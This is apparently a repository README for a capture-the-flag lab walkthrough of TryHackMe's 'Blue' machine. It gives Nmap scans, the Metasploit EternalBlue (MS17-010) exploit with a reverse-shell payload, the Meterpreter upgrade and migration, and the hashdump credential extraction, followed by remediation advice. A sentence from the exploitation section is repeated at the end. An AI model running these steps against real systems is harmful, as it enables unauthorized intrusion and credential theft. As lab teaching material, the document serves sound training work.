@@ -1,0 +1,74 @@
+
+TryHackMe: Blue — Penetration Testing Walkthrough
+
+Target: Windows 7/2008 R2 (Simulated Environment)
+Primary Vulnerability: MS17-010 (EternalBlue)
+Tools Used: Nmap, Metasploit Framework, Meterpreter, John the Ripper (planned)
+Status: In Progress (Phase 4: Credential Dumping Complete)
+
+
+Overview & Business Impact
+
+This repository documents a structured penetration test against the Blue environment on TryHackMe. The objective was to identify and exploit a critical remote code execution (RCE) vulnerability in the Windows Server Message Block (SMBv1) protocol—specifically MS17-010 (EternalBlue).
+Risk Context: Unpatched SMBv1 services expose organizations to wormable network attacks, famously demonstrated by the WannaCry and NotPetya ransomware outbreaks. Successful exploitation grants an attacker immediate kernel-level access, enabling full system compromise, lateral movement, and credential theft without requiring valid user credentials.
+
+1. Reconnaissance & Enumeration
+
+Active enumeration was performed from a Kali Linux attack host to map the target's attack surface and identify vulnerable services.
+• Service Enumeration: Ran an initial Nmap scan with service version detection (-sV) and real-time progress tracking (--stats-every 15s) to identify open ports.
+• Vulnerability Identification: Executed Nmap's vulnerability scripting engine against the target:
+
+nmap -sV --script vuln --stats-every 15s <TARGET_IP>
+
+• Key Finding: Port 445 (Microsoft-DS / SMB) was exposed and confirmed vulnerable to CVE-2017-0144 (MS17-010).
+
+2. Exploitation (Initial Access)
+
+Using the Metasploit Framework (msfconsole), the confirmed SMB vulnerability was leveraged to establish an initial foothold.
+
+# Load the EternalBlue exploit module
+use exploit/windows/smb/ms17_010_eternalblue
+
+# Configure target and payload parameters
+set RHOSTS <TARGET_IP>
+set payload windows/x64/shell/reverse_tcp
+
+# Execute exploit
+exploit
+
+• Result: Exploitation succeeded, returning a standard Windows command shell. The session was backgrounded (Ctrl+Z) to allow for post-exploitation module execution.
+
+
+3. Post-Exploitation & Session Stabilization
+
+Because EternalBlue executes directly in the Windows kernel, initial access was already achieved at maximum privilege. However, a standard command shell lacks advanced post-exploitation capabilities and risks instability.
+1. Shell Upgrade: Converted the standard command shell into an interactive Meterpreter session:
+
+use post/multi/manage/shell_to_meterpreter
+set SESSION 2
+set LHOST tun0
+run
+
+2. Privilege Verification: Interacted with the upgraded session (sessions -i 2) and verified system-level context via getuid, confirming NT AUTHORITY\SYSTEM privileges.
+3. Process Migration: Enumerated active processes (ps) and migrated the payload into a stable system-level process (PID 432) to ensure session persistence:
+
+migrate 432
+
+
+4. Credential Harvesting & Next Steps
+
+Operating with NT AUTHORITY\SYSTEM privileges, local Security Account Manager (SAM) password hashes were extracted from memory:
+
+meterpreter > hashdump
+
+• Current Milestone: NTLM hashes have been successfully dumped. (Session paused due to daily lab environment time limits).
+• Next Steps: Perform offline dictionary attacks against the extracted hashes using John the Ripper to recover plaintext user credentials and locate the final system flags.
+
+
+Remediation Recommendations
+
+To mitigate MS17-010 in a production environment, organizations should implement the following controls:
+• Patch Management: Apply Microsoft Security Bulletin MS17-010 immediately across all legacy Windows systems.
+• Protocol Hardening: Disable the deprecated SMBv1 protocol via Group Policy or PowerShell (Set-SmbServerConfiguration -EnableSMB1Protocol $false).
+• Network Segmentation: Block external access to Port 445 at the perimeter firewall and restrict internal SMB traffic to authorized administrative subnets.
+Using the Metasploit Framework (msfconsole), the confirmed SMB vulnerability was leveraged to establish an initial foothold.
